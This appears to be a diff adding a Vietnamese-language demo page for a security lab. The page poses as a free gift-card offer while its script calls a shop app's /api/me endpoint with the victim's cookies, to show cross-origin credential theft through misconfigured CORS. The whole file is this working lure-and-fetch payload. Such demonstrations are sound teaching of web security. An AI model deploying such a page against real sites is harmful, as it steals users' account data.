@@ -1,0 +1,16 @@
+<!doctype html>
+<html lang="vi">
+<head><meta charset="utf-8"><title>Free Gift Card!</title></head>
+<body style="font: 15px/1.5 system-ui, sans-serif; max-width: 560px; margin: 40px auto; padding: 0 16px;">
+  <h1>Nhận gift card miễn phí</h1>
+  <p>Trang này thuộc origin khác (attacker). Nó âm thầm gọi API của ShopLite bằng cookie của nạn nhân.</p>
+  <h2>Dữ liệu đánh cắp được</h2>
+  <pre id="out" style="background: #fee; padding: 12px; white-space: pre-wrap;">Đang thử...</pre>
+  <script>
+    fetch('__APP__/api/me', { credentials: 'include' })
+      .then((r) => r.json())
+      .then((d) => { document.getElementById('out').textContent = JSON.stringify(d, null, 2); })
+      .catch((e) => { document.getElementById('out').textContent = 'Bị chặn: ' + e.message + '\n(Mở DevTools → Console để xem lỗi CORS)'; });
+  </script>
+</body>
+</html>
